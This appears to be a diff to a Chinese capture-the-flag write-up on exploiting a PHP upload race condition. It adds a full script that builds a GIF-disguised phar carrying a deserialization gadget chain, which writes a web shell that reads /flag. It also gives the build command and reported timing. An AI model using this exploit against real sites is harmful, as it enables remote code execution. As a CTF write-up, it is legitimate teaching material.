@@ -69,9 +69,35 @@ open('shell.gif', 'wb').write(out)
 ## 4. 条件竞争
 
 - `upload.php` 先把文件移动到 `uploads/` 再做 `getimagesize`；不合法也不是立即删除，而是 `usleep(500000)` 后才 `unlink`
-- 含 `__HALT_COMPILER` 的标准 phar 过不了 `getimagesize`，但文件落盘后仍有约 0.5 秒存在于 `uploads/`
+- 含 `__HALT_COMPILER` 的标准 phar 会被判非法，但文件落盘后仍有约 0.5 秒存在于 `uploads/`
 - 上传的同时不断请求首页，利用图库 `glob('uploads/*')` 的回显拿到新文件名，在删除前请求 `phar://uploads/<name>.gif`
-- 具体用标准 phar，metadata 里写 `uploads/race.php`
+- 用 PHP 生成标准 phar，stub 前置 GIF 头，metadata 里 `path` 写 `uploads/race.php`，`data` 写木马：
+
+```php
+<?php
+class Cache { public $driver; public function __destruct() { if ($this->driver) { $this->driver->save(); } } }
+class FileDriver { public $path; public $data; public function save() { @file_put_contents($this->path, $this->data); } }
+
+$gif = base64_decode('R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw==');
+$driver = new FileDriver();
+$driver->path = 'uploads/race.php';
+$driver->data = '<?= `cat /flag` ?>';
+$cache = new Cache();
+$cache->driver = $driver;
+
+$out = __DIR__ . '/race.phar';
+@unlink($out);
+$p = new Phar($out);
+$p->startBuffering();
+$p->addFromString('a.txt', 'x');
+$p->setStub($gif . '<?php __HALT_COMPILER(); ?>');
+$p->setMetadata($cache);
+$p->stopBuffering();
+unset($p);
+rename($out, __DIR__ . '/race_std.gif');
+```
+
+- 运行 `php -d phar.readonly=0 gen_race.php` 生成 `race_std.gif`，上传的就是它
 - 实测上传请求总耗时约 0.69s，约 0.40s 时从首页拿到新文件名并完成触发；上传返回“不是合法图片，已删除”后，访问 `/uploads/race.php` 成功拿到 flag
 - 这时上传的 GIF 已被删除，再下载返回 404
 - 这条路要抢 0.5 秒窗口；TAR phar 本身是合法图片会一直保留，触发更稳
